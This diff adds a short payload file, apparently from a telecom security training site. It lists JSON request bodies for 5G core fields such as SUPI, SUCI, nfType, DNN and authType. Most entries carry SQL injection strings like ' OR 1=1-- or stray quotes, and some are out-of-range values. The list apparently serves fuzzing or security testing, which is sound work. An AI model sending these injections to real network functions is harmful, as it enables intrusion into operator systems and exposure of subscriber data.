@@ -1,0 +1,27 @@
+# TelcoSec Academy - https://app.telcosec.net/
+
+{"supi": "imsi-123456789012345' OR 1=1--"}
+{"supi": "imsi-123456789012345\" OR \"1\"=\"1"}
+{"supi": "imsi-999999999999999"}
+{"supi": "nai-user@domain.com' OR 1=1--"}
+{"suci": "suci-0-262-01-0-0-0-1234567890' OR 1=1--"}
+{"suci": "suci-0-262-01-0-0-0-1234567890\" OR \"1\"=\"1"}
+{"peir": "imei-123456789012345'"}
+{"gpsi": "msisdn-1234567890'"}
+{"nfInstanceId": "00000000-0000-0000-0000-000000000000'"}
+{"nfInstanceId": "ffffffff-ffff-ffff-ffff-ffffffffffff"}
+{"nfType": "AMF'"}
+{"nfType": "AMF\""}
+{"smContextRef": "urn:uuid:00000000-0000-0000-0000-000000000000'"}
+{"pduSessionId": -1}
+{"pduSessionId": 256}
+{"pduSessionId": "1'"}
+{"snssai": {"sst": 1, "sd": "FFFFFF'"}}
+{"snssai": {"sst": 256, "sd": "000000"}}
+{"dnn": "internet'"}
+{"dnn": "internet\""}
+{"ueId": "imsi-123456789012345'"}
+{"servingNfId": "00000000-0000-0000-0000-000000000000'"}
+{"authType": "5G_AKA'"}
+{"authType": "EAP_AKA_PRIME\""}
+{"authenticationInfo": {"authenticationMethod": "5G_AKA'"}}
